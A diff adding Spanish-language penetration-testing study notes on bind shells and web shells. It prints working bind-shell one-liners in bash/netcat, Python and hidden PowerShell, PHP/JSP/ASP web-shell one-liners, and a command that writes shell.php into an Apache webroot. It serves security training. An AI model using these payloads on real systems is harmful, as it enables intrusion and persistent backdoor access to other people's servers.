@@ -270,3 +270,90 @@ Un Shell inverso es útil cuando queremos obtener una conexión rápida y confia
 
 Sin embargo, un Shell inverso puede ser muy frágil, una vez que el comando de shell inverso se detiene, o si perdemos nuestra conexión por cualquier razón, tendríamos que usar el exploit inicial para ejecutar el comando de shell inverso nuevamente y recuperar nuestro acceso.
 
+### Bind Shell 
+
+Otro tipo de shell es un Bind Shell. A diferencia de un Reverse Shell que se conecta a nosotros, tendremos que conectarnos a él en el puerto de escucha de los objetivos.
+
+Una vez que ejecutamos un comando Bind Shell, comenzará a escuchar en un puerto del host remoto y vinculará el shell de ese host, es decir, Bash o PowerShell, a ese puerto. Tenemos que conectarnos a ese puerto con netcat, y obtendremos el control a través de un shell en ese sistema.
+
+Los siguientes son comandos confiables que podemos usar para iniciar un shell de enlace:
+
+`$> rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc -lvp [puerto] >/tmp/f`
+
+![image](https://user-images.githubusercontent.com/115948997/225823863-6c129fac-aa0a-49dc-ae3d-88a969014599.png)
+
+`python -c 'exec("""import socket as s,subprocess as sp;s1=s.socket(s.AF_INET,s.SOCK_STREAM);s1.setsockopt(s.SOL_SOCKET,s.SO_REUSEADDR, 1);s1.bind(("[ip]",[puerto]));s1.listen(1);c,a=s1.accept();\nwhile True: d=c.recv(1024).decode();p=sp.Popen(d,shell=True,stdout=sp.PIPE,stderr=sp.PIPE,stdin=sp.PIPE);c.sendall(p.stdout.read()+p.stderr.read())""")'`
+
+![image](https://user-images.githubusercontent.com/115948997/225824125-a62c57ca-35ba-4400-bff7-1713b46cd6e6.png)
+
+`PS> powershell -NoP -NonI -W Hidden -Exec Bypass -Command $listener = [System.Net.Sockets.TcpListener]1234; $listener.start();$client = $listener.AcceptTcpClient();$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + " ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close();`
+
+![image](https://user-images.githubusercontent.com/115948997/225824177-5c728c23-7f90-42fd-a24f-a59486a5b0b7.png)
+
+### Netcat Shell
+
+Una vez que ejecutamos el comando bind shell, deberíamos tener un shell esperándonos en el puerto especificado. Ahora podemos conectarnos a él.
+Podemos usar netcat para conectarse a ese puerto y obtener una conexión al shell:
+
+![image](https://user-images.githubusercontent.com/115948997/225824473-1b059949-ef41-41e0-9826-0eef46914b83.png)
+
+Como podemos ver, estamos directamente en una sesión de bash y podemos interactuar con el sistema objetivo directamente. 
+
+A diferencia de un shell inverso, si soltamos nuestra conexión a un shell bind por cualquier razón, podemos conectarnos de nuevo a él y obtener otra conexión inmediatamente. Sin embargo, si el comando bind shell se detiene por cualquier razón, o si el host remoto se reinicia, todavía perderíamos nuestro acceso al host remoto y tendremos que explotarlo de nuevo para obtener acceso.
+
+### Web Shell
+
+El tipo final de shell que tenemos es un Web Shell. Un Web Shell es típicamente un script web, es decir, PHP o ASPX, que acepta nuestro comando a través de parámetros de solicitud HTTP como GET o POST, ejecuta nuestro comando e imprime su salida en la página web.
+
+**Escribir un shell web**
+
+En primer lugar, necesitamos escribir nuestro shell web que tomaría nuestro comando a través de una solicitud GET, ejecutarlo e imprimir su salida. Un script de shell web es típicamente un one-liner que es muy corto y se puede memorizar fácilmente. 
+
+Los siguientes son algunos scripts de shell web cortos comunes para idiomas web comunes:
+
+`<?php system($_REQUEST["cmd"]); ?>`
+
+![image](https://user-images.githubusercontent.com/115948997/225825441-dcf231cf-50df-4d63-9953-a2eb88027f85.png)
+
+`<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>`
+
+![image](https://user-images.githubusercontent.com/115948997/225825488-4c982f98-970a-447e-a30c-b993d673cecd.png)
+
+`<% eval request("cmd") %>`
+
+![image](https://user-images.githubusercontent.com/115948997/225825579-46106b64-abb9-4641-8dc8-0be4d11bb468.png)
+
+**Subir un Shell Web**
+
+Una vez que tengamos nuestro shell web, necesitamos colocar nuestro script shell web en el directorio web del host remoto (webroot) para ejecutar el script a través del navegador web. Esto puede ser a través de una vulnerabilidad en una función de carga (lfi/rfi), que nos permitiría escribir uno de nuestros shells en un archivo, i.e. shell.php y subirlo, y luego acceder a nuestro archivo subido para ejecutar comandos.
+
+Sin embargo, si solo tenemos ejecución remota de comandos a través de un exploit, podemos escribir nuestro shell directamente a la webroot para acceder a él a través de la web. Por lo tanto, el primer paso es identificar dónde está la raíz web. Las siguientes son las raíces web predeterminadas para servidores web comunes:
+
+* Apache - /var/www/html/
+* Nginx - /usr/local/nginx/html/
+* IIS - c:\inetpub\wwwroot\
+* XAMPP - C:\xampp\htdocs\
+
+Podemos comprobar estos directorios para ver qué webroot está en uso y luego usar echo para escribir nuestro shell web. Por ejemplo, si estamos atacando un host Linux que ejecuta Apache, podemos escribir un shell PHP con el siguiente comando:
+
+`echo '<?php system($_REQUEST["cmd"]); ?>' > /var/www/html/shell.php`
+
+![image](https://user-images.githubusercontent.com/115948997/225825902-062a48aa-6463-430c-bd7b-986e6cf49328.png)
+
+**Acceso a Web Shell**
+
+Una vez que escribimos nuestro shell web, podemos acceder a él a través de un navegador o mediante cURL. 
+
+Podemos visitar la página shell.php en el sitio web comprometido, y usar ? cmd=id para ejecutar el comando id:
+
+![image](https://user-images.githubusercontent.com/115948997/225826055-d7918bab-a760-47b9-9b1b-940fdcf85096.png)
+
+Usando cURL: 
+
+![image](https://user-images.githubusercontent.com/115948997/225826133-da367cfb-152e-43bd-8f59-a704277456c3.png)
+
+Como podemos ver, podemos seguir cambiando el comando para obtener su salida. Una gran ventaja de un shell web es que evitaría cualquier restricción de firewall en su lugar, ya que no abrirá una nueva conexión en un puerto pero se ejecutará en el puerto web en 80 o 443, o cualquier puerto que la aplicación web esté utilizando. Otro gran beneficio es que si el host comprometido se reinicia, el shell web todavía estaría en su lugar, y podemos acceder a él y obtener la ejecución de comandos sin explotar el host remoto de nuevo.
+
+Por otro lado, una shell web no es tan interactiva como las shell inversas y bind ya que tenemos que seguir solicitando una URL diferente para ejecutar nuestros comandos. Aún así, en casos extremos, es posible codificar un script Python para automatizar este proceso y darnos un shell web semi-interactivo justo dentro de nuestro terminal.
+
+
